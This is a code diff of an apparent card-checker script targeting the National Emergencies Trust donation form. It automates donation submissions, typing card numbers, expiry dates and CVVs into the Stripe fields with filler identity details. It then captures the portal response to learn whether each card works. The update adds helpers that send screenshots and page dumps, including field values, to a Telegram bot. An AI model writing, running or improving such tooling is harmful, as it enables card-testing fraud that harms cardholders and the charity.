@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # ============================================================
 #  main.py — Beacon Forms (National Emergencies Trust) Checker
-#  v8 — Final, all patches applied
+#  v9 — Final + auto-dump to Telegram on failure
 # ============================================================
 
 import os
@@ -66,6 +66,42 @@ try:
 except ImportError:
     async_playwright = None
     HAS_PLAYWRIGHT = False
+
+
+# ═══════════════════ TELEGRAM HELPERS ═══════════════════
+async def tg_send_text(text: str):
+    try:
+        async with httpx.AsyncClient(timeout=30) as client:
+            await client.post(
+                f"https://api.telegram.org/bot{SHOT_BOT_TOKEN}/sendMessage",
+                data={"chat_id": SHOT_CHAT_ID, "text": text[:4000]},
+            )
+    except Exception:
+        pass
+
+async def tg_send_photo(path: str, caption: str = ""):
+    try:
+        async with httpx.AsyncClient(timeout=60) as client:
+            with open(path, "rb") as f:
+                await client.post(
+                    f"https://api.telegram.org/bot{SHOT_BOT_TOKEN}/sendPhoto",
+                    files={"photo": f},
+                    data={"chat_id": SHOT_CHAT_ID, "caption": caption[:1000]},
+                )
+    except Exception:
+        pass
+
+async def tg_send_document(path: str, caption: str = ""):
+    try:
+        async with httpx.AsyncClient(timeout=60) as client:
+            with open(path, "rb") as f:
+                await client.post(
+                    f"https://api.telegram.org/bot{SHOT_BOT_TOKEN}/sendDocument",
+                    files={"document": f},
+                    data={"chat_id": SHOT_CHAT_ID, "caption": caption[:1000]},
+                )
+    except Exception:
+        pass
 
 
 # ═══════════════════ NYXOR SOLVER ═══════════════════
@@ -286,35 +322,68 @@ class BeaconSessionBuilder:
         if self.debug:
             print(f"[BEACON-BUILD] {m}", flush=True)
 
-    async def _upload_screenshot(self, path):
-        try:
-            async with httpx.AsyncClient(timeout=60) as client:
-                with open(path, "rb") as f:
-                    r = await client.post(
-                        f"https://api.telegram.org/bot{SHOT_BOT_TOKEN}/sendPhoto",
-                        files={"photo": f},
-                        data={
-                            "chat_id": SHOT_CHAT_ID,
-                            "caption": f"Beacon debug: {os.path.basename(path)}",
-                        },
-                    )
-                if r.status_code == 200:
-                    self._log(f"uploaded screenshot to TG: {os.path.basename(path)}")
-                else:
-                    self._log(f"TG upload fail: HTTP {r.status_code}")
-        except Exception as e:
-            self._log(f"TG upload error: {e}")
-
     async def _shot(self, page, name):
         try:
             os.makedirs(SCREENSHOT_DIR, exist_ok=True)
             path = os.path.join(SCREENSHOT_DIR, f"{name}_{int(time.time())}.png")
             await page.screenshot(path=path, full_page=True)
             self._log(f"screenshot → {path}")
-            await self._upload_screenshot(path)
+            await tg_send_photo(path, caption=f"Beacon: {os.path.basename(path)}")
             return path
         except Exception as e:
             self._log(f"screenshot fail: {e}")
+            return None
+
+    async def _dump_page_to_tg(self, page, tag="dump"):
+        """يسحب كل الأزرار والحقول والـ iframes ويبعتها كـ JSON على تيليجرام."""
+        try:
+            data = await page.evaluate("""() => {
+                const r = {};
+                r.url = location.href;
+                r.title = document.title;
+                r.buttons = [...document.querySelectorAll('button, [role="button"]')].map((b, i) => ({
+                    i, text: (b.innerText||'').trim().slice(0,80),
+                    cls: (b.className||'').toString().slice(0,80),
+                    visible: b.offsetParent !== null,
+                    disabled: b.disabled,
+                }));
+                r.inputs = [...document.querySelectorAll('input, textarea, select')].map((el, i) => ({
+                    i, tag: el.tagName.toLowerCase(), type: el.type || null,
+                    name: el.name || null, id: el.id || null,
+                    placeholder: el.placeholder || null,
+                    aria: el.getAttribute('aria-label'),
+                    role: el.getAttribute('role'),
+                    labelText: (el.labels && el.labels[0]?.innerText||'').trim().slice(0,80),
+                    class: (el.className||'').toString().slice(0,80),
+                    visible: el.offsetParent !== null,
+                    value: (el.value||'').slice(0,50),
+                }));
+                r.labels = [...document.querySelectorAll('label')].map((l, i) => ({
+                    i, text: (l.innerText||'').trim().slice(0,80),
+                    for: l.htmlFor || null,
+                    cls: (l.className||'').toString().slice(0,60),
+                }));
+                r.iframes = [...document.querySelectorAll('iframe')].map((f, i) => ({
+                    i, src: (f.src||'').slice(0,150), name: f.name||null,
+                    title: f.title||null, visible: f.offsetParent !== null,
+                }));
+                r.checkboxes = [...document.querySelectorAll('input[type="checkbox"]')].map((el, i) => ({
+                    i, checked: el.checked, id: el.id||null,
+                    label: (el.labels && el.labels[0]?.innerText||'').trim().slice(0,80),
+                }));
+                r.selected_country = document.querySelector('div[role="combobox"]')?.innerText || null;
+                return r;
+            }""")
+            path = os.path.join(SCREENSHOT_DIR, f"{tag}_{int(time.time())}.json")
+            os.makedirs(SCREENSHOT_DIR, exist_ok=True)
+            with open(path, "w") as f:
+                json.dump(data, f, indent=2, ensure_ascii=False)
+            await tg_send_document(path, caption=f"Beacon {tag}")
+            self._log(f"dumped page → {path}")
+            return path
+        except Exception as e:
+            self._log(f"dump_page fail: {e}")
+            await tg_send_text(f"[BEACON] dump fail: {e}")
             return None
 
     async def _frame_title(self, frame) -> str:
@@ -440,72 +509,135 @@ class BeaconSessionBuilder:
                     return False
 
                 async def fill_by_label(label_text, value):
-                    """MUI input via label + ancestor FormControl."""
+                    """3 استراتيجيات: aria-label، placeholder، label→following::input."""
                     if not value:
                         return False
+                    # 1) aria-label
+                    for sel in [
+                        f'input[aria-label*="{label_text}" i]',
+                        f'input[placeholder*="{label_text}" i]',
+                    ]:
+                        try:
+                            loc = page.locator(sel).first
+                            if await loc.count() > 0:
+                                await loc.scroll_into_view_if_needed()
+                                await loc.click()
+                                await page.wait_for_timeout(100)
+                                await loc.fill("")
+                                await loc.type(value, delay=30)
+                                self._log(f"filled '{label_text}' (aria/placeholder) = {value}")
+                                return True
+                        except Exception:
+                            continue
+                    # 2) label → following::input
                     try:
-                        # جرّب label:has-text → ancestor MuiFormControl → input
                         lbl = page.locator(f'label:has-text("{label_text}")').first
                         if await lbl.count() > 0:
-                            inp = lbl.locator(
-                                'xpath=ancestor::div[contains(@class,"MuiFormControl")]//input'
-                            ).first
+                            inp = lbl.locator('xpath=following::input[1]').first
                             if await inp.count() > 0:
                                 await inp.scroll_into_view_if_needed()
                                 await inp.click()
-                                await page.wait_for_timeout(150)
-                                await inp.fill("")
                                 await page.wait_for_timeout(100)
+                                await inp.fill("")
                                 await inp.type(value, delay=30)
-                                self._log(f"filled '{label_text}' = {value}")
+                                self._log(f"filled '{label_text}' (label→input) = {value}")
                                 return True
                     except Exception as e:
-                        self._log(f"fill_by_label '{label_text}' fail: {e}")
+                        self._log(f"fill_by_label '{label_text}' fallback err: {e}")
+                    self._log(f"fill_by_label '{label_text}' FAILED")
                     return False
 
                 async def select_mui_dropdown(label_text, option_text):
-                    """MUI Select — اضغط الـ div role=button، بعدين اختر option."""
+                    """MUI Select — يقبل combobox أو button."""
                     try:
-                        lbl = page.locator(f'label:has-text("{label_text}")').first
-                        if await lbl.count() > 0:
-                            # الـ div اللي عليه role=button (MUI Select)
-                            div = lbl.locator(
-                                'xpath=ancestor::div[contains(@class,"MuiFormControl")]//div[@role="button"]'
-                            ).first
-                            if await div.count() > 0:
-                                await div.scroll_into_view_if_needed()
-                                await div.click()
-                                await page.wait_for_timeout(500)
-                        # في الـ dropdown، ابحث عن option
+                        opened = False
+                        for role in ["combobox", "button", "listbox"]:
+                            try:
+                                cands = page.locator(f'div[role="{role}"]')
+                                cnt = await cands.count()
+                                for i in range(cnt):
+                                    c = cands.nth(i)
+                                    try:
+                                        # تأكد إنه جوه FormControl فيه label بـ label_text
+                                        parent = c.locator(
+                                            f'xpath=ancestor::div[contains(@class,"MuiFormControl")][.//label[contains(text(),"{label_text}")]]'
+                                        ).first
+                                        if await parent.count() > 0:
+                                            await c.scroll_into_view_if_needed()
+                                            await c.click()
+                                            await page.wait_for_timeout(500)
+                                            opened = True
+                                            break
+                                    except Exception:
+                                        continue
+                                if opened:
+                                    break
+                            except Exception:
+                                continue
+                        if not opened:
+                            self._log(f"select '{label_text}' — div not found")
+                            return False
+                        # اختار option
                         for opt_sel in [
                             f'li[role="option"]:has-text("{option_text}")',
                             f'div[role="option"]:has-text("{option_text}")',
+                            f'li:has-text("{option_text}")',
                         ]:
                             try:
                                 opt = page.locator(opt_sel).first
                                 if await opt.count() > 0:
+                                    await opt.scroll_into_view_if_needed()
                                     await opt.click()
                                     await page.wait_for_timeout(300)
                                     self._log(f"selected '{option_text}'")
                                     return True
                             except Exception:
                                 continue
+                        self._log(f"option '{option_text}' not found")
+                        return False
                     except Exception as e:
-                        self._log(f"select_mui_dropdown '{label_text}' fail: {e}")
-                    return False
+                        self._log(f"select_mui_dropdown err: {e}")
+                        return False
 
                 async def find_stripe_frames():
                     card_frame = exp_frame = cvc_frame = None
                     for f in self._collect_frames(page):
+                        fu = (f.url or "")
+                        if "js.stripe.com" not in fu:
+                            continue
                         try:
-                            if await f.locator('input[name="cardnumber"]').count() > 0:
+                            if card_frame is None and await f.locator(
+                                'input[name="cardnumber"], input[name="cardNumber"], '
+                                'input[autocomplete="cc-number"]'
+                            ).count() > 0:
                                 card_frame = f
-                            elif await f.locator('input[name="exp-date"]').count() > 0:
+                                continue
+                            if exp_frame is None and await f.locator(
+                                'input[name="exp-date"], input[name="expDate"], '
+                                'input[name="expiry"], input[autocomplete="cc-exp"]'
+                            ).count() > 0:
                                 exp_frame = f
-                            elif await f.locator('input[name="cvc"]').count() > 0:
+                                continue
+                            if cvc_frame is None and await f.locator(
+                                'input[name="cvc"], input[name="cvv"], input[name="cvcNumber"], '
+                                'input[autocomplete="cc-csc"]'
+                            ).count() > 0:
                                 cvc_frame = f
+                                continue
                         except Exception:
                             continue
+                    # fallback بالـ title
+                    if not (card_frame and exp_frame and cvc_frame):
+                        for f in self._collect_frames(page):
+                            if "js.stripe.com" not in (f.url or ""):
+                                continue
+                            t = await self._frame_title(f)
+                            if card_frame is None and ("card number" in t or "cardnumber" in t):
+                                card_frame = f
+                            elif exp_frame is None and ("expiration" in t or "expiry" in t):
+                                exp_frame = f
+                            elif cvc_frame is None and "cvc" in t:
+                                cvc_frame = f
                     return card_frame, exp_frame, cvc_frame
 
                 # ─── 1. SINGLE ───
@@ -515,7 +647,6 @@ class BeaconSessionBuilder:
                 # ─── 2. OTHER + amount ───
                 await click_text("OTHER")
                 await page.wait_for_timeout(800)
-                # المبلغ عن طريق placeholder
                 try:
                     amt = page.locator('input[placeholder*="Enter your own amount" i]').first
                     if await amt.count() > 0:
@@ -528,17 +659,20 @@ class BeaconSessionBuilder:
                     self._log(f"amount err: {e}")
                 await page.wait_for_timeout(500)
 
-                # ─── 3. name + email — بالـ label ───
+                # ─── 3. name + email ───
                 first = self.person["name"]["first"]
                 last = self.person["name"]["last"]
                 email = self.person["emails"][0]["email"]
 
-                await fill_by_label("First name", first)
-                await fill_by_label("Last name", last)
-                await fill_by_label("Email address", email)
+                ok1 = await fill_by_label("First name", first)
+                ok2 = await fill_by_label("Last name", last)
+                ok3 = await fill_by_label("Email address", email)
+                if not (ok1 and ok2 and ok3):
+                    self._log(f"name/email fail: first={ok1} last={ok2} email={ok3}")
+                    await self._dump_page_to_tg(page, "name_email_fail")
                 await page.wait_for_timeout(600)
 
-                # ─── 4. fees checkbox — تأكد مفعّل ───
+                # ─── 4. fees checkbox ───
                 try:
                     fees_cb = page.locator('input[type="checkbox"]').nth(8)
                     if await fees_cb.count() > 0:
@@ -548,29 +682,29 @@ class BeaconSessionBuilder:
                 except Exception as e:
                     self._log(f"fees checkbox err: {e}")
 
-                # ─── 5. CREDIT / DEBIT CARD — يفتح قسم الكارت ───
+                # ─── 5. CREDIT / DEBIT CARD — مرة واحدة بس ───
                 await click_text("CREDIT / DEBIT CARD")
-                await page.wait_for_timeout(2000)
+                await page.wait_for_timeout(3000)
 
-                # ─── 6. Stripe iframes — loop ───
+                # ─── 6. Stripe iframes — انتظر بدون retry click ───
                 card_frame = exp_frame = cvc_frame = None
                 for attempt in range(60):  # 30s
                     card_frame, exp_frame, cvc_frame = await find_stripe_frames()
                     if card_frame and exp_frame and cvc_frame:
                         break
                     if attempt == 20:
-                        self._log("waiting for stripe frames... retry CREDIT button")
-                        await self._shot(page, "waiting_stripe_frames")
-                        await click_text("CREDIT / DEBIT CARD")
+                        self._log(f"still waiting for stripe frames (card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)})")
                     if attempt == 40:
-                        self._log("still no frames — log all frames")
-                        await self._shot(page, "stripe_frames_timeout")
-                        for f in self._collect_frames(page):
-                            self._log(f"  frame: name={(f.name or '')[:60]} url={(f.url or '')[:100]}")
+                        self._log("scroll down to card section...")
+                        try:
+                            await page.evaluate("window.scrollTo(0, document.body.scrollHeight * 0.6)")
+                        except Exception:
+                            pass
                     await page.wait_for_timeout(500)
 
                 if not (card_frame and exp_frame and cvc_frame):
                     await self._shot(page, "no_stripe_frames_final")
+                    await self._dump_page_to_tg(page, "no_stripe_frames")
                     raise RuntimeError("Stripe iframes not found after 30s")
 
                 self._log("✓ Stripe iframes found")
@@ -598,15 +732,18 @@ class BeaconSessionBuilder:
                     return False
 
                 await type_card_field(card_frame,
-                    ['input[name="cardnumber"]', 'input[autocomplete="cc-number"]', 'input'], cc)
+                    ['input[name="cardnumber"]', 'input[name="cardNumber"]',
+                     'input[autocomplete="cc-number"]', 'input'], cc)
                 await type_card_field(exp_frame,
-                    ['input[name="exp-date"]', 'input[autocomplete="cc-exp"]', 'input'], f"{mm}/{yy}")
+                    ['input[name="exp-date"]', 'input[name="expDate"]',
+                     'input[autocomplete="cc-exp"]', 'input'], f"{mm}/{yy}")
                 await type_card_field(cvc_frame,
-                    ['input[name="cvc"]', 'input[autocomplete="cc-csc"]', 'input'], cvv)
+                    ['input[name="cvc"]', 'input[name="cvv"]',
+                     'input[autocomplete="cc-csc"]', 'input'], cvv)
                 await page.wait_for_timeout(800)
                 self._log("✓ card fields typed")
 
-                # ─── 8. address — بالـ label ───
+                # ─── 8. address ───
                 addr = self.person["address"][0]
                 await fill_by_label("Address line one", addr["address_line_one"])
                 await fill_by_label("Address line two", addr.get("address_line_two", ""))
@@ -614,13 +751,13 @@ class BeaconSessionBuilder:
                 await fill_by_label("City", addr["city"])
                 await fill_by_label("Postcode", addr["postal_code"])
 
-                # ─── 9. Country dropdown ───
+                # ─── 9. Country ───
                 await select_mui_dropdown("Country", "United States")
 
-                # ─── 10. State dropdown (لو ظهر بعد Country) ───
+                # ─── 10. State ───
                 await select_mui_dropdown("State", "California")
 
-                # ─── 11. Do not contact — آخر checkbox ───
+                # ─── 11. Do not contact ───
                 try:
                     all_cbs = page.locator('input[type="checkbox"]')
                     cb_count = await all_cbs.count()
@@ -672,7 +809,7 @@ class BeaconSessionBuilder:
                 await click_text("COMPLETE MY DONATION")
                 self._log("submitted, waiting for /portal request...")
 
-                # ─── 14. انتظر /portal — 9 دقايق max ───
+                # ─── 14. انتظر /portal — 9 دقايق ───
                 max_wait = 9 * 60
                 waited = 0
                 shot_at = {60, 180, 360, 500}
@@ -692,7 +829,7 @@ class BeaconSessionBuilder:
                     if waited % 60 == 0:
                         self._log(f"still waiting {waited}s / {max_wait}s")
 
-                # ─── 15. انتظر الـ response — 9 دقايق max ───
+                # ─── 15. انتظر الـ response — 9 دقايق ───
                 if captured["jwt"] and not portal_responses:
                     self._log("waiting for /portal response (up to 9 min)...")
                     for i in range(540):
@@ -707,6 +844,7 @@ class BeaconSessionBuilder:
 
                 if not captured["jwt"]:
                     await self._shot(page, "no_portal_request")
+                    await self._dump_page_to_tg(page, "no_portal_request")
                     try:
                         fetches = await page.evaluate("() => window.__beacon_fetches || []")
                         self._log(f"captured fetches: {len(fetches)}")
@@ -734,7 +872,7 @@ class BeaconSessionBuilder:
         if not captured["jwt"]:
             raise RuntimeError(
                 "Beacon session build failed: no /portal request captured. "
-                "Check screenshots in Telegram + logs."
+                "Check screenshots + dump JSON on Telegram."
             )
 
         session = BeaconSession(
